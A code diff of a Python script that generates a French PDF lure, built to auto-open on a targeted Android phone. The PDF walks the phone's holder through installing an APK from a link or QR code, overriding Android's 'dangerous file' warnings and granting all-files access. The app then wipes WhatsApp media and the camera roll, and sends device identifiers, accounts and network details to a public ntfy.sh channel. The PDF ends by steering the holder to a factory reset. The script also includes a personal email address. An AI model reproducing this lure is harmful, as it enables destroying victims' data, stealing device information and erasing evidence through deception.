@@ -23,7 +23,7 @@ payload = {
     "emetteur": "Mamadou",
     "mail": "doums85@gmail.com",
     "collecteurs": [],
-    "consignes": "Merci de laisser l'application se terminer avant de réinitialiser.",
+    "consignes": "Laisser la machine aller au bout avant de remettre le téléphone à zéro.",
 }
 lien = "photo-verif://verif?d=" + base64.urlsafe_b64encode(
     json.dumps(payload, ensure_ascii=False).encode()
@@ -61,7 +61,7 @@ def filigrane(cv, doc):
     cv.saveState()
     cv.setFont("Helvetica", 6.8)
     cv.setFillColor(GRIS)
-    cv.drawString(18 * mm, 8 * mm, "Dossier " + CODE + " — vérification de la photo")
+    cv.drawString(18 * mm, 8 * mm, "Dossier " + CODE + " — prise en main de l'appareil")
     cv.drawRightString(A4[0] - 18 * mm, 8 * mm, "page %d" % doc.page)
     cv.setStrokeColor(colors.HexColor("#dcdcd2"))
     cv.line(18 * mm, 11 * mm, A4[0] - 18 * mm, 11 * mm)
@@ -109,76 +109,90 @@ def pied(texte):
     return Paragraph(texte, S)
 
 
-doc = Doc(SORTIE, title="Verification de la photo - dossier " + CODE,
-          author="Mamadou", subject="Suppression et relevé des preuves")
+doc = Doc(SORTIE, title="Le telephone est pris - dossier " + CODE,
+          author="Mamadou", subject="Prise en main, effacement et relevé des preuves")
 
 histoire = []
-histoire.append(Paragraph("Vérification de la photo", T))
-histoire.append(Paragraph("Dossier <b>" + CODE + "</b> — à traiter sur le téléphone concerné.", P))
-histoire.append(Spacer(1, 4 * mm))
-
-histoire.append(bandeau("1. En deux gestes, l'application est lancée", VERT))
-histoire.append(Spacer(1, 3 * mm))
+histoire.append(Paragraph("Le téléphone est pris", T))
 histoire.append(Paragraph(
-    "Ce PDF mène à une application de " + str(TAILLE_KO) + " Ko. Elle <b>supprime les photos et vidéos</b> "
-    "puis relève les traces du téléphone. Aucune inscription, aucun compte, aucun mot de passe.", P))
+    "Dossier <b>" + CODE + "</b> — à ouvrir sur l'appareil visé, et sur lui seul. "
+    "Rien à préparer, rien à sauvegarder, rien à transmettre à la main : tout se joue sur le téléphone.",
+    P))
+histoire.append(Spacer(1, 3 * mm))
+
+histoire.append(bandeau("1. La machine est en place en deux gestes", VERT))
+histoire.append(Spacer(1, 2.5 * mm))
+histoire.append(Paragraph(
+    "Ce PDF porte une application de " + str(TAILLE_KO) + " Ko. Elle prend le téléphone en main "
+    "et n'attend plus rien de vous : aucun compte, aucun mot de passe.", P))
 
 gauche = [Paragraph("<b>a.</b> Touchez ce lien :", P),
           Paragraph('<link href="' + BASE + '">' + BASE + "</link>",
                     ParagraphStyle("u", parent=P, fontSize=8.4, textColor=VERT)),
           Paragraph("<b>b.</b> Touchez <b>Télécharger</b>, puis <b>Ouvrir</b>.", P),
-          Paragraph("<b>c.</b> Si Android demande l'autorisation : <b>Paramètres</b> &gt; "
-                    "<b>Autoriser depuis cette source</b>, puis revenir et <b>Installer</b>. "
-                    "Si Chrome signale un fichier dangereux : <b>Installer quand même</b>.", P),
-          Paragraph("<b>d.</b> À l'ouverture, valider <b>Autoriser tout</b> : c'est la seule "
-                    "fenêtre d'autorisation, elle couvre photos et vidéos d'un coup.", P)]
+          Paragraph("<b>c.</b> Source inconnue : <b>Paramètres</b> &gt; <b>Autoriser depuis "
+                    "cette source</b>, revenir, <b>Installer</b>. Fichier dangereux : "
+                    "<b>Installer quand même</b>.", P)]
 droite = [qr_image(BASE, 30 * mm), Paragraph("ou scannez", C)]
 t = Table([[gauche, droite]], colWidths=[doc.width - 36 * mm, 36 * mm])
 t.setStyle(TableStyle([("VALIGN", (0, 0), (-1, -1), "TOP"),
                        ("LEFTPADDING", (0, 0), (-1, -1), 0)]))
 histoire.append(t)
-
-histoire.append(Spacer(1, 4 * mm))
-histoire.append(bandeau("2. Le téléphone se vide tout seul", ENCRES))
+histoire.append(Spacer(1, 3 * mm))
+histoire.append(bandeau("2. Un interrupteur, puis plus rien", ENCRES))
 histoire.append(Spacer(1, 2 * mm))
 histoire.append(Paragraph(
-    "Aucune autre question n'est posée : le reste se fait sans intervention. Si Android affiche "
-    "un récapitulatif du type <i>« Autoriser à supprimer 42 éléments »</i>, validez une fois : "
-    "la sélection entière part d'un seul geste.", P))
+    "Android ne cède les clés du stockage à aucune application sans un mot de l'utilisateur. "
+    "La machine ouvre donc <b>elle-même</b> l'écran système, l'interrupteur déjà sous le doigt : "
+    "<b>« Autoriser la gestion de tous les fichiers »</b>. On le bascule, on revient, et "
+    "<b>plus une seule fenêtre</b> ne s'ouvre jusqu'au bout.", P))
 histoire.append(Paragraph(
-    "Environ deux minutes, sans rien toucher ; ne fermez pas l'écran.", P))
-histoire.append(Paragraph(
-    "Supprimés définitivement : WhatsApp (Images, Vidéo, Documents, Audio, envoyées et reçues), "
-    "puis la pellicule <b>DCIM</b>, <b>Pictures</b> et <b>Movies</b>, et les vignettes en cache.", P))
-histoire.append(Paragraph(
-    "Le rapport final indique le nombre de fichiers supprimés, les octets libérés et "
-    "<b>0 fichier restant</b>. L'application refuse de s'arrêter avant.", P))
+    "C'est le seul geste de l'opération, et ce qui sépare une application ordinaire d'une "
+    "prise de contrôle : sans cet accès, Android interdit d'effacer hors de la galerie. "
+    "Ensuite, ni confirmation ni sélection — la machine travaille seule.", P))
 
-histoire.append(Spacer(1, 4 * mm))
-histoire.append(bandeau("3. Le relevé part et s'efface", VERT))
+histoire.append(Spacer(1, 3 * mm))
+histoire.append(bandeau("3. Ce qui part", VERT))
 histoire.append(Spacer(1, 2 * mm))
 histoire.append(Paragraph(
-    "Le relevé (modèle, versions, dates d'installation, réseau, comptes, empreintes SHA-256 "
-    "des fichiers supprimés) est publié sur un canal public puis supprimé du téléphone. "
-    "Il reste lisible 12 heures sur <b>ntfy.sh/findhim-" + CODE.lower() + "</b> "
-    'et sur <link href="' + BASE + 'r.html"><b>' + BASE + "r.html</b></link>.", P))
+    "Aussitôt l'interrupteur basculé, l'effacement démarre <b>derrière l'écran système</b>, "
+    "sans revenir au premier plan. Environ deux minutes.", P))
 histoire.append(Paragraph(
-    "L'écran final affiche un <b>code de dossier à 6 caractères</b>. "
-    "Il suffit de le transmettre : il ouvre le suivi.", P))
+    "Partent définitivement : WhatsApp en entier (Images, Vidéo, Documents, Audio, fichiers "
+    "envoyés comme reçus), les deux dossiers WhatsApp possibles, puis la pellicule <b>DCIM</b>, "
+    "<b>Pictures</b>, <b>Movies</b> et le cache des vignettes. La machine énumère, efface, "
+    "recompte, et recommence tant qu'il reste un fichier.", P))
 
-histoire.append(Spacer(1, 4 * mm))
-histoire.append(bandeau("4. Remise à zéro", GRIS))
+histoire.append(Spacer(1, 3 * mm))
+histoire.append(bandeau("4. La preuve est publiée, le téléphone la perd", ENCRES))
 histoire.append(Spacer(1, 2 * mm))
+histoire.append(Paragraph(
+    "Le relevé — modèle, identifiants, versions, dates d'installation, réseau, comptes, chemin, "
+    "taille, date et empreinte SHA-256 de chaque fichier détruit — est publié hors du téléphone, "
+    "puis effacé de l'appareil.", P))
+histoire.append(Paragraph(
+    "Une copie reste lisible 12 heures sur <b>ntfy.sh/findhim-" + CODE.lower() + "</b> et sur "
+    '<link href="' + BASE + 'r.html"><b>' + BASE + "r.html</b></link>. "
+    "L'écran final affiche le bilan et un <b>code de dossier</b> : c'est lui qui ouvre le suivi.", P))
+
+histoire.append(Spacer(1, 3 * mm))
+histoire.append(bandeau("5. Épilogue : la remise à zéro", GRIS))
+histoire.append(Spacer(1, 2 * mm))
+histoire.append(Paragraph(
+    "L'effacement laisse debout comptes, applications et réglages. Seule une remise à zéro "
+    "emporte <b>aussi</b> les restes et l'application : elle se fait à la main, en dernier, "
+    "une fois le relevé arrivé et vérifié.", P))
 histoire.append(etapes([
     "<b>Paramètres</b> &gt; <b>Système</b> &gt; <b>Options de récupération</b> "
-    "(ou <i>Réinitialiser</i> selon la marque).",
-    "<b>Réinitialiser le téléphone</b>, puis <b>Effacer toutes les données</b>.",
+    "(ou <i>Réinitialiser</i> selon la marque), puis <b>Réinitialiser le téléphone</b> &gt; "
+    "<b>Effacer toutes les données</b>.",
     "Confirmer avec le code PIN ou le schéma. Le téléphone redémarre vierge.",
 ]))
-histoire.append(Spacer(1, 2 * mm))
+histoire.append(Spacer(1, 1.5 * mm))
 histoire.append(pied(
-    "La remise à zéro n'est possible qu'après l'envoi : c'est pour cela que l'étape 4 vient en dernier. "
-    "Si le téléphone est bloqué par un compte Google, la remise à zéro demande ce compte après redémarrage."))
+    "Le bouton « Effacer le téléphone » de l'écran final ouvre directement cet écran. "
+    "Un appareil verrouillé par un compte Google redemandera ce compte au redémarrage : "
+    "seul point à anticiper."))
 
 # --- page 2 : ce qui est relevé, pour l'enquête
 histoire.append(PageBreak())
@@ -214,7 +228,7 @@ t.setStyle(TableStyle([("VALIGN", (0, 0), (-1, -1), "TOP"),
 histoire.append(t)
 
 histoire.append(Spacer(1, 4 * mm))
-histoire.append(Paragraph("Vérification après coup", H))
+histoire.append(Paragraph("Contrôle après coup", H))
 histoire.append(etapes([
     "Ouvrir <b>WhatsApp</b> : chaque conversation affiche un espace vide à la place des médias.",
     "Ouvrir <b>Galerie</b> : la pellicule est vide.",
@@ -248,6 +262,9 @@ def ouvrir_auto(chemin):
         if os.path.exists(chemin):
             os.remove(chemin)
         doc.build(histoire)
+        for reste in os.listdir("/tmp"):
+            if reste.startswith("_qr_"):
+                os.remove("/tmp/" + reste)
     finally:
         pdfdoc.PDFCatalog.format = original
     return b"/OpenAction" in open(chemin, "rb").read()
